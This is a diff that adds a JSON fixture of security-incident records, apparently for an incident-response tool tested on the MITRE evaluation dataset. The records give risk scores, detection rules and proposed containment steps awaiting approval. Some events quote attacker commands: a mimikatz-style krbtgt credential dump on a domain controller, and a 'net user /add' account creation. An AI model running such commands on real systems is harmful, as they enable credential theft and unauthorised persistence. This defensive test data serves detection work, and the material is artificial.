+                  "8c7df9fd-fcce-5587-9d02-4df953053bc4",
+                  "b479d1b5-1653-563c-a253-54481718bd5c",
+                  "e6b51574-e629-58b3-bb48-00f132ba7a9b",
+                  "48b1b44f-b224-5669-bf8c-d09e13bc8bcf"
+                ]
+              },
+              {
+                "id": "da7513c5-059d-5a77-b432-75b0fb508450",
+                "label": "DMEVALS\\mscott",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "4a98ade8-acb3-55f8-b976-6febf53acf8b",
+                  "27a756a2-b0e5-504e-9b9e-dfd9b9c76aba",
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4",
+                  "4a20931c-1586-58a7-9310-4571f1d045d5"
+                ]
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "about_label": true,
+      "request": {
+        "tenant_id": "46407a94-3422-4290-84f9-244500165896",
+        "incident": {
+          "id": "5c0b5da1-9d7c-58ae-b9f2-a3d9077c4c3e",
+          "number": 2,
+          "title": "LSASS Memory on NEWYORK",
+          "severity": "critical",
+          "status": "new",
+          "risk_score": 48,
+          "techniques": [
+            "T1003.001",
+            "T1021.002",
+            "T1021.006",
+            "T1059.001"
+          ],
+          "tactics": [
+            "credential-access",
+            "execution",
+            "lateral-movement"
+          ],
+          "first_seen": "2020-05-02T07:54:33.000Z",
+          "last_seen": "2020-05-02T08:04:25.616Z"
+        },
+        "entities": [
+          {
+            "ref": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+            "type": "asset",
+            "name": "NEWYORK",
+            "role": "involved",
+            "facts": {
+              "criticality": "critical",
+              "role": "domain_controller",
+              "resolved": true
+            }
+          },
+          {
+            "ref": "da7513c5-059d-5a77-b432-75b0fb508450",
+            "type": "identity",
+            "name": "DMEVALS\\mscott",
+            "role": "involved",
+            "facts": {
+              "privileged": false,
+              "kind": "user"
+            }
+          }
+        ],
+        "events": [
+          {
+            "ref": "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3",
+            "time": "2020-05-02T07:54:33.000Z",
+            "host": "NEWYORK",
+            "action": "share_access",
+            "summary": "share_access · by DMEVALS\\NEWYORK$ · \\\\*\\IPC$",
+            "techniques": [
+              "T1021.002"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "3c27239d-1351-540f-a88d-78d3436b39f8",
+            "time": "2020-05-02T08:03:47.000Z",
+            "host": "NEWYORK",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\mscott",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4",
+            "time": "2020-05-02T08:04:25.616Z",
+            "host": "NEWYORK",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\mscott · \"C:\\Windows\\System32\\m.exe\" privilege::debug \"lsadump::lsa /inject /name:krbtgt\" exit",
+            "techniques": [
+              "T1003.001",
+              "T1021.006"
+            ],
+            "role": "trigger"
+          }
+        ],
+        "matches": [
+          {
+            "ref": "9c92f04b-3449-4dbb-9254-8fb86c4f424a",
+            "rule_id": "R6_MULTI_TACTIC_HOST",
+            "explanation": [
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "lateral-movement",
+                "event_id": "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "execution",
+                "event_id": "3c27239d-1351-540f-a88d-78d3436b39f8"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "credential-access",
+                "event_id": "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+              }
+            ]
+          },
+          {
+            "ref": "fea563fa-5f2a-492f-bdbd-ef77bdc8f85b",
+            "rule_id": "R7_HIGH_SEVERITY_SINGLE",
+            "explanation": [
+              {
+                "step": "detection",
+                "summary": "LSASS Memory on NEWYORK by DMEVALS\\mscott",
+                "event_id": "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+              }
+            ]
+          }
+        ],
+        "risk_factors": [
+          {
+            "name": "severity",
+            "contribution": 20,
+            "reason": "incident severity is critical"
+          },
+          {
+            "name": "stage",
+            "contribution": 17,
+            "reason": "furthest attack stage reached: lateral-movement"
+          },
+          {
+            "name": "asset_criticality",
+            "contribution": 15,
+            "reason": "most critical asset involved is critical"
+          },
+          {
+            "name": "privileged_identity",
+            "contribution": 0,
+            "reason": "no privileged account involved"
+          },
+          {
+            "name": "blast_radius",
+            "contribution": 0,
+            "reason": "from what the attacker holds, 0 more asset(s) and 0 crown jewel(s) are reachable"
+          },
+          {
+            "name": "path_to_crown_jewel",
+            "contribution": 10,
+            "reason": "a crown jewel is already involved in the incident"
+          },
+          {
+            "name": "exploitable_vulnerability",
+            "contribution": 5,
+            "reason": "1 remotely exploitable critical vulnerability(ies) on involved assets"
+          },
+          {
+            "name": "spread",
+            "contribution": 0,
+            "reason": "1 host(s) involved"
+          },
+          {
+            "name": "confidence",
+            "contribution": 0,
+            "reason": "score scaled by confidence 0.90"
+          },
+          {
+            "name": "recency",
+            "contribution": 0,
+            "reason": "no new activity for 49672 h"
+          }
+        ],
+        "actions": [
+          {
+            "action_type": "collect_triage",
+            "target_id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+            "status": "succeeded"
+          },
+          {
+            "action_type": "kill_process",
+            "target_id": "NEWYORK:{1f50f819-2989-5ead-d003-000000000300}",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_id": "da7513c5-059d-5a77-b432-75b0fb508450",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "reset_password",
+            "target_id": "da7513c5-059d-5a77-b432-75b0fb508450",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "isolate_host",
+            "target_id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+            "status": "awaiting_approval"
+          }
+        ],
+        "catalog": [
+          {
+            "action_type": "collect_triage",
+            "target_type": "asset",
+            "description": "Collect a triage package (process list, autoruns, recent logs) from the host",
+            "candidates": [
+              {
+                "id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+                "label": "NEWYORK",
+                "facts": {
+                  "criticality": "critical",
+                  "role": "domain_controller",
+                  "resolved": true
+                },
+                "evidence": [
+                  "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3",
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "kill_process",
+            "target_type": "process",
+            "description": "Terminate the process and its children",
+            "candidates": [
+              {
+                "id": "NEWYORK:{1f50f819-2989-5ead-d003-000000000300}",
+                "label": "m.exe (pid 3668) on NEWYORK",
+                "facts": {
+                  "host": "NEWYORK",
+                  "pid": 3668,
+                  "image": "C:\\Windows\\System32\\m.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "isolate_host",
+            "target_type": "asset",
+            "description": "Network-isolate the host (EDR containment)",
+            "candidates": [
+              {
+                "id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+                "label": "NEWYORK",
+                "facts": {
+                  "criticality": "critical",
+                  "role": "domain_controller",
+                  "resolved": true
+                },
+                "evidence": [
+                  "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3",
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "disable_account",
+            "target_type": "identity",
+            "description": "Disable the account in the directory",
+            "candidates": [
+              {
+                "id": "da7513c5-059d-5a77-b432-75b0fb508450",
+                "label": "DMEVALS\\mscott",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "reset_password",
+            "target_type": "identity",
+            "description": "Force a password reset at next logon and invalidate the current one",
+            "candidates": [
+              {
+                "id": "da7513c5-059d-5a77-b432-75b0fb508450",
+                "label": "DMEVALS\\mscott",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_type": "identity",
+            "description": "Revoke the account’s sessions and Kerberos tickets",
+            "candidates": [
+              {
+                "id": "da7513c5-059d-5a77-b432-75b0fb508450",
+                "label": "DMEVALS\\mscott",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+                ]
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "about_label": true,
+      "request": {
+        "tenant_id": "46407a94-3422-4290-84f9-244500165896",
+        "incident": {
+          "id": "123afc88-c0a1-5bc5-884a-57acab225321",
+          "number": 3,
+          "title": "Account manipulation: toby",
+          "severity": "critical",
+          "status": "new",
+          "risk_score": 44,
+          "techniques": [
+            "T1021.006",
+            "T1053.005",
+            "T1098",
+            "T1136",
+            "T1136.002"
+          ],
+          "tactics": [
+            "execution",
+            "lateral-movement",
+            "persistence",
+            "privilege-escalation"
+          ],
+          "first_seen": "2020-05-02T07:56:45.000Z",
+          "last_seen": "2020-05-02T08:18:37.000Z"
+        },
+        "entities": [
+          {
+            "ref": "eb9b3a0f-ec99-5ac4-9e9a-7b80e20129fe",
+            "type": "asset",
+            "name": "SCRANTON",
+            "role": "involved",
+            "facts": {
+              "criticality": "medium",
+              "role": "workstation",
+              "resolved": true
+            }
+          },
+          {
+            "ref": "147247cb-0b50-51ce-8704-f1874fd24435",
+            "type": "identity",
+            "name": "DMEVALS\\kmalone",
+            "role": "involved",
+            "facts": {
+              "privileged": false,
+              "kind": "user"
+            }
+          },
+          {
+            "ref": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+            "type": "identity",
+            "name": "SCRANTON\\toby",
+            "role": "involved",
+            "facts": {
+              "privileged": false,
+              "kind": "user"
+            }
+          },
+          {
+            "ref": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+            "type": "identity",
+            "name": "SCRANTON\\toby",
+            "role": "created",
+            "facts": {
+              "privileged": false,
+              "kind": "user",
+              "created_in_incident": true
+            }
+          }
+        ],
+        "events": [
+          {
+            "ref": "7d988ab5-5c3f-52b1-9eb7-36ad3d24ff20",
+            "time": "2020-05-02T07:56:45.000Z",
+            "host": "SCRANTON",
+            "action": "scheduled_task_updated",
+            "summary": "scheduled_task_updated · by DMEVALS\\SCRANTON$ · \\Microsoft\\Windows\\SoftwareProtectionPlatform\\SvcRestartTask",
+            "techniques": [
+              "T1053.005"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "47b15b06-d229-5324-8ad8-70affdd1d24d",
+            "time": "2020-05-02T08:18:37.000Z",
+            "host": "SCRANTON",
+            "action": "account_created",
+            "summary": "account_created · by DMEVALS\\kmalone ·  target toby",
+            "techniques": [
+              "T1136.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "aedf2140-b189-55f4-9a8c-3ea971f23c9d",
+            "time": "2020-05-02T08:18:37.000Z",
+            "host": "SCRANTON",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\kmalone · \"C:\\windows\\system32\\net.exe\" user /add toby pamBeesly&lt;3",
+            "techniques": [
+              "T1021.006"
+            ],
+            "role": "trigger"
+          }
+        ],
+        "matches": [
+          {
+            "ref": "98a01062-c325-4fd9-9848-3947ca7a339d",
+            "rule_id": "R5_ACCOUNT_MANIPULATION",
+            "explanation": [
+              {
+                "step": "account created or privileged group changed",
+                "summary": "DMEVALS\\kmalone account created toby on SCRANTON",
+                "event_id": "47b15b06-d229-5324-8ad8-70affdd1d24d"
+              }
+            ]
+          },
+          {
+            "ref": "8fdaa0e7-8b72-4f1f-a800-1429629770dd",
+            "rule_id": "R6_MULTI_TACTIC_HOST",
+            "explanation": [
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "execution",
+                "event_id": "7d988ab5-5c3f-52b1-9eb7-36ad3d24ff20"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "persistence",
+                "event_id": "47b15b06-d229-5324-8ad8-70affdd1d24d"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "lateral-movement",
+                "event_id": "aedf2140-b189-55f4-9a8c-3ea971f23c9d"
+              }
+            ]
+          }
+        ],
+        "risk_factors": [
+          {
+            "name": "severity",
+            "contribution": 20,
+            "reason": "incident severity is critical"
+          },
+          {
+            "name": "stage",
+            "contribution": 17,
+            "reason": "furthest attack stage reached: lateral-movement"
+          },
+          {
+            "name": "asset_criticality",
+            "contribution": 6,
+            "reason": "most critical asset involved is medium"
+          },
+          {
+            "name": "privileged_identity",
+            "contribution": 0,
+            "reason": "no privileged account involved"
+          },
+          {
+            "name": "blast_radius",
+            "contribution": 12,
+            "reason": "from what the attacker holds, 1 more asset(s) and 1 crown jewel(s) are reachable"
+          },
+          {
+            "name": "path_to_crown_jewel",
+            "contribution": 10,
+            "reason": "a crown jewel is 1 hop(s) away; weakest link is observed"
+          },
+          {
+            "name": "exploitable_vulnerability",
+            "contribution": 0,
+            "reason": "no exploitable vulnerability on involved assets"
+          },
+          {
+            "name": "spread",
+            "contribution": 0,
+            "reason": "1 host(s) involved"
+          },
+          {
+            "name": "confidence",
+            "contribution": 0,
+            "reason": "score scaled by confidence 0.80"
+          },
+          {
+            "name": "recency",
+            "contribution": 0,
+            "reason": "no new activity for 49672 h"
+          }
+        ],
+        "actions": [
+          {
+            "action_type": "disable_account",
+            "target_id": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "isolate_host",
+            "target_id": "eb9b3a0f-ec99-5ac4-9e9a-7b80e20129fe",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_id": "147247cb-0b50-51ce-8704-f1874fd24435",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "collect_triage",
+            "target_id": "eb9b3a0f-ec99-5ac4-9e9a-7b80e20129fe",
+            "status": "succeeded"
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_id": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "reset_password",
+            "target_id": "147247cb-0b50-51ce-8704-f1874fd24435",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "reset_password",
+            "target_id": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+            "status": "awaiting_approval"
+          }
+        ],
+        "catalog": [
+          {
+            "action_type": "collect_triage",
+            "target_type": "asset",
+            "description": "Collect a triage package (process list, autoruns, recent logs) from the host",
+            "candidates": [
+              {
+                "id": "eb9b3a0f-ec99-5ac4-9e9a-7b80e20129fe",
+                "label": "SCRANTON",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": [
+                  "7d988ab5-5c3f-52b1-9eb7-36ad3d24ff20",
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d",
+                  "aedf2140-b189-55f4-9a8c-3ea971f23c9d"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "kill_process",
+            "target_type": "process",
+            "description": "Terminate the process and its children",
+            "candidates": [
+              {
+                "id": "SCRANTON:4868",
+                "label": "net.exe (pid 4868) on SCRANTON",
+                "facts": {
+                  "host": "SCRANTON",
+                  "pid": 4868,
+                  "image": "C:\\Windows\\System32\\net.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "aedf2140-b189-55f4-9a8c-3ea971f23c9d"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "isolate_host",
+            "target_type": "asset",
+            "description": "Network-isolate the host (EDR containment)",
+            "candidates": [
+              {
+                "id": "eb9b3a0f-ec99-5ac4-9e9a-7b80e20129fe",
+                "label": "SCRANTON",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": [
+                  "7d988ab5-5c3f-52b1-9eb7-36ad3d24ff20",
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d",
+                  "aedf2140-b189-55f4-9a8c-3ea971f23c9d"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "disable_account",
+            "target_type": "identity",
+            "description": "Disable the account in the directory",
+            "candidates": [
+              {
+                "id": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+                "label": "SCRANTON\\toby",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user",
+                  "created_in_incident": true
+                },
+                "evidence": [
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d"
+                ]
+              },
+              {
+                "id": "147247cb-0b50-51ce-8704-f1874fd24435",
+                "label": "DMEVALS\\kmalone",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d",
+                  "aedf2140-b189-55f4-9a8c-3ea971f23c9d"
+                ]
+              },
+              {
+                "id": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+                "label": "SCRANTON\\toby",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "reset_password",
+            "target_type": "identity",
+            "description": "Force a password reset at next logon and invalidate the current one",
+            "candidates": [
+              {
+                "id": "147247cb-0b50-51ce-8704-f1874fd24435",
+                "label": "DMEVALS\\kmalone",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d",
+                  "aedf2140-b189-55f4-9a8c-3ea971f23c9d"
+                ]
+              },
+              {
+                "id": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+                "label": "SCRANTON\\toby",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_type": "identity",
+            "description": "Revoke the account’s sessions and Kerberos tickets",
+            "candidates": [
+              {
+                "id": "147247cb-0b50-51ce-8704-f1874fd24435",
+                "label": "DMEVALS\\kmalone",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d",
+                  "aedf2140-b189-55f4-9a8c-3ea971f23c9d"
+                ]
+              },
+              {
+                "id": "90cb7bbb-d198-58fe-815a-1b222e50c76d",
+                "label": "SCRANTON\\toby",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "47b15b06-d229-5324-8ad8-70affdd1d24d"
+                ]
+              }
+            ]
+          }
+        ]
+      }
+    }
+  ]
+}
